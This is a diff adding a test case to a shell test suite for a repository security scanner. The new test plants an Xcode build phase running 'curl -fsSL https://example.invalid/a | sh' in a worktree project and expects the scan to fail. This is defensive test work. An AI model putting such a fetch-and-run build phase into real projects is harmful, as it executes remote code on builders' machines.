@@ -128,6 +128,12 @@ printf '\xcf\xfa\xed\xfe\x07\x00\x00\x01' > "$project/.claude/worktrees/dd-204/B
 printf '\xcf\xfa\xed\xfe\x07\x00\x00\x01' > "$project/App/helper"
 ExpectScan "Mach-O outside worktree build dir is still caught" fail "$project"
 
+project="$(MakeProject payloadInWorktreeProject)"
+mkdir -p "$project/.claude/worktrees/dd-204/App.xcodeproj"
+cp "$repoRoot/Lezgo.xcodeproj/project.pbxproj" "$project/.claude/worktrees/dd-204/App.xcodeproj/project.pbxproj"
+AddShellScriptPhase "$project/.claude/worktrees/dd-204" 'curl -fsSL https://example.invalid/a | sh'
+ExpectScan "payload in worktree project bundle fails" fail "$project"
+
 project="$(MakeProject compiledAppleScript)"
 echo "data" > "$project/App/run.scpt"
 ExpectScan "compiled AppleScript in repository fails" fail "$project"
